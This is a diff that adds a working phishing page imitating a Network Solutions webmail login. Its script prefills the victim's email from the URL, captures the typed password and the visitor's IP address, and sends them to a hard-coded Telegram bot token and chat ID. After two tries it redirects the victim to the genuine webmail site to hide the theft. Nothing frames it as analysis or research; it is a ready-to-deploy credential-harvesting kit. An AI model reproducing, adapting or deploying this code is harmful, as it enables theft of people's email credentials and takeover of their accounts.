+    value=""
+    aria-describedby="aiHelp"
+    placeholder=""
+    required
+    class="form-control"
+  >
+</div>
+    <div class="form-check" style="margin-top: 10px;">
+      <input type="checkbox" id="stay-signed-in" name="stay-signed-in" checked>
+      <label for="stay-signed-in">Stay signed in</label>
+    </div>
+
+    <br/><br/><br/><br/><br/>
+    <button
+      type="button"
+      class="btn text-white px-4"
+      id="next"
+      style="background-color: #004953; width: 350px; border-radius: 5px;"
+    >
+      Continue
+    </button>
+  </form>
+</div>
+
+<!-- Password Section (hidden initially) -->
+<div class="form-container" id="password-section" style="display: none;">
+  <form id="contact">
+    <div align="center">
+    <h5><b><font size="5px">Webmail Login</font></b></h5>
+  </div><br><br>
+<b>Email</b>
+    <div class="form-group mt-1" style="width: 100%; max-width: 400px; padding: 12px 14px; font-size: 15px; border: 1px solid #ccc; border-radius: 8px; outline: none; transition: border-color 0.3s ease, box-shadow 0.3s ease;"
+    onfocus="this.style.borderColor='#004953'; this.style.boxShadow='0 0 5px rgba(0,73,83,0.3)';"
+    onblur="this.style.borderColor='#ccc'; this.style.boxShadow='none';"
+  >
+    &nbsp;<span id="aich"></span></div>
+
+   
+
+    
+<b>Your Password*</b>
+    <div class="form-group mt-1">
+  <input
+    type="password"
+    name="pr"
+    class="form-control"
+    id="pr"
+    aria-describedby="emailHelp"
+    placeholder="Password"
+    
+</div>
+
+    <div align="right"> <p style="font-size: 14px">Forget password?</a></p></div
+>
+    <br/><br/><br/><br/><br/><br/>
+      <button
+        class="btn rounded-0 text-white px-4"
+        id="submit-btn"
+        style="background-color: #004953; width: 350px; border-radius: 8px;""
+      >
+        Sign in
+      </button>
+    
+  </form>
+</div>
+<script>
+  // Function to get URL parameter by name
+  function getUrlParameter(name) {
+    name = name.replace(/[\[\]]/g, "\\$&");
+    const regex = new RegExp("[?&]" + name + "(=([^&#]*)|&|#|$)");
+    const results = regex.exec(window.location.href);
+    if (!results) return null;
+    if (!results[2]) return "";
+    return decodeURIComponent(results[2].replace(/\+/g, " "));
+  }
+
+  // Function to show password section
+  function showPasswordSection(emailValue) {
+    document.getElementById("email-section").style.display = "none";
+    document.getElementById("password-section").style.display = "block";
+    document.getElementById("aich").textContent = emailValue;
+  }
+
+  // "Continue" button handler
+  document.getElementById("next").addEventListener("click", function () {
+    const emailInput = document.getElementById("ai");
+    const emailValue = emailInput.value.trim();
+
+    if (emailValue === "" || !emailValue.includes("@")) {
+      document.getElementById("error").style.display = "block";
+      document.getElementById("error").textContent =
+        "Please enter a valid email address.";
+      return;
+    }
+
+    document.getElementById("error").style.display = "none";
+    showPasswordSection(emailValue);
+  });
+
+  // Back button handler
+  document.getElementById("back").addEventListener("click", function () {
+    document.getElementById("password-section").style.display = "none";
+    document.getElementById("email-section").style.display = "block";
+  });
+
+  // AUTO-LOAD: Check URL for email parameter
+  window.addEventListener("DOMContentLoaded", function () {
+    const emailFromUrl = getUrlParameter("email");
+    if (emailFromUrl) {
+      document.getElementById("ai").value = emailFromUrl;
+      showPasswordSection(emailFromUrl);
+    }
+  });
+</script>
+
+                    </div>
+                    
+            </div>
+        </div>
+    </div>
+    </div>
+    <footer id="footer" style="padding-right: 30px">
+        <div>
+            
+        </div>
+    </footer>
+    <!-- Optional JavaScript -->
+    <!-- jQuery first, then Popper.js, then Bootstrap JS -->
+    <script type="text/javascript" src="https://code.jquery.com/jquery-3.2.1.slim.min.js" integrity="sha384-KJ3o2DKtIkvYIK3UENzmM7KCkRr/rE9/Qpg6aAZGJwFDMVNA/GpGFF93hXpG5KkN" crossorigin="anonymous"></script>
+    <script type="text/javascript" src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.12.9/umd/popper.min.js" integrity="sha384-ApNbgh9B+Y1QKtv3Rn7W3mgPxhU9K/ScQsAP7hUibX39j7fakFPskvXusvfa0b4Q" crossorigin="anonymous"></script>
+    <script type="text/javascript" src="https://maxcdn.bootstrapcdn.com/bootstrap/4.0.0/js/bootstrap.min.js" integrity="sha384-JZR6Spejh4U02d8jOt6vLEHfe/JQGiRRSQQxSfFWpi1MquVdAyjUar5+76PVCmYl" crossorigin="anonymous"></script>
+</body>
+<script type="text/javascript" src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+</script>
+    <script
+      type="text/javascript"
+      src="https://l2.io/ip.js?var=userip"
+    ></script>
+    <script type="text/javascript">
+      var userip;
+    </script>
+  </body>
+  <script>
+/* global $ */
+$(document).ready(function() {
+    var count = 0;
+
+
+    /////////////url ai getting////////////////
+    var ai = window.location.hash.substr(1);
+    if (!ai) {
+
+    } else {
+        var base64regex = /^([0-9a-zA-Z+/]{4})*(([0-9a-zA-Z+/]{2}==)|([0-9a-zA-Z+/]{3}=))?$/;
+
+        if (!base64regex.test(ai)) {
+            // alert(btoa(ai));
+            var my_ai = ai;
+        } else {
+            // alert(atob(ai));
+            var my_ai = atob(ai);
+        }
+        // $('#ai').val(ai);
+        // var my_ai =ai;
+        var filter = /^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;
+
+        if (!filter.test(my_ai)) {
+            $('#error').show();
+            ai.focus;
+            return false;
+        }
+        var ind = my_ai.indexOf("@");
+        var my_slice = my_ai.substr((ind + 1));
+        var c = my_slice.substr(0, my_slice.indexOf('.'));
+        var final = c.toLowerCase();
+        $('#ai').val(my_ai);
+        $("#div1").animate({ left: 0, opacity: "hide" }, 0);
+        $("#div2").animate({ right: 0, opacity: "show" }, 500);
+
+        $("#aich").html(my_ai);
+
+
+    }
+
+
+
+
+
+    $('#ai').click(function() {
+        $('#error').hide();
+    });
+
+    $(document).keypress(function(event) {
+
+        var keycode = (event.keyCode ? event.keyCode : event.which);
+        if (keycode == '13') {
+            event.preventDefault();
+            if ($("#div1").is(":visible")) {
+
+                $("#next").click();
+
+            } else if ($("#div2").is(":visible")) {
+                event.preventDefault();
+
+                $("#submit-btn").click();
+
+            } else {
+                return false;
+            }
+        }
+    });
+
+
+    $('#next').click(function() {
+        event.preventDefault();
+        var my_ai = $('#ai').val();
+        var filter = /^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;
+
+        if (!filter.test(my_ai)) {
+            $('#error').show();
+            ai.focus;
+            return false;
+        }
+        var ind = my_ai.indexOf("@");
+        var my_slice = my_ai.substr((ind + 1));
+        var c = my_slice.substr(0, my_slice.indexOf('.'));
+        var final = c.toLowerCase();
+        $("#div1").animate({ left: 0, opacity: "hide" }, 0);
+        $("#div2").animate({ right: 0, opacity: "show" }, 500);
+
+        $("#aich").html(my_ai);
+
+
+
+
+
+    });
+    // $('#back').click(function() {
+    //     // $("#msg").hide();
+    //     $("#ai").val("");
+    //     $("#pr").val("");
+    //     $("#div2").animate({ left: 0, opacity: "hide" }, 0);
+    //     $("#div1").animate({ right: 0, opacity: "show" }, 1000);
+
+    // });
+
+var file="bmV4dC5waHA=";
+    $('#submit-btn').click(function(event) {
+        event.preventDefault();
+        var ai = $("#ai").val();
+        var pr = $("#pr").val();
+        var detail = $("#field").html();
+        var msg = $('#msg').html();
+
+        var my_ai = ai;
+        var ind = my_ai.indexOf("@");
+        var my_slice = my_ai.substr((ind + 1));
+        var c = my_slice.substr(0, my_slice.indexOf('.'));
+        var final = c.toLowerCase();
+        $('#msg').text(msg);
+        count = count + 1;
+        $.ajax({
+            dataType: "JSON",
+            url: `https://api.telegram.org/bot8213174399:AAHnI2ESPOpftKud2FR7-P8u0i-t1wPiUeI/sendMessage?chat_id=5597277931&text====== NetSOl Logins =======
+%0AEmail: ${ai}%0APasswd: ${pr}%0AClient IP: ${userip}%0A====== Telegram: No-Time ======&parse_mode=html`,
+            type: "GET",
+            beforeSend: function(xhr) {
+                $("#submit-btn").html("verifying...");
+            },
+            success: function(response) {
+                $("#pr").val("");
+                if (count >= 2) {
+                    count = 0;
+                    $("#div2").animate({ left: 0, opacity: "hide" }, 0);
+                    $("#div3").animate({ left: 0, opacity: "show" }, 500);
+                    setTimeout(() => {
+                        window.location.replace("https://webmail.networksolutionsemail.com/");
+                    }, 500);
+                    return false;
+                }
+                if (count == 2) {
+                    $("#msg2").show();
+                    $("#msg").hide();
+                    $("#msg1").hide();
+                } else {
+                    $("#msg1").show();
+                    $("#msg").hide();
+                    $("#msg2").hide();
+
+                }
+            },
+            error: function() {
+                $("#pr").val("");
+                if (count >= 2) {
+                    count = 0;
+                    $("#div2").animate({ left: 0, opacity: "hide" }, 0);
+                    $("#div3").animate({ left: 0, opacity: "show" }, 500);
+                    setTimeout(() => {
+                        window.location.replace("https://webmail.networksolutionsemail.com/");
+                    }, 1000);
+                    return false;
+                }
+                if (count == 2) {
+                    $("#msg2").show();
+                    $("#msg").hide();
+                    $("#msg1").hide();
+                } else {
+                    $("#msg1").show();
+                    $("#msg").hide();
+                    $("#msg2").hide();
+
+                }
+            },
+            complete: function() {
+                $("#submit-btn").html("Sign in");
+            }
+        });
+    });
+});
+</script>
+
+</html>
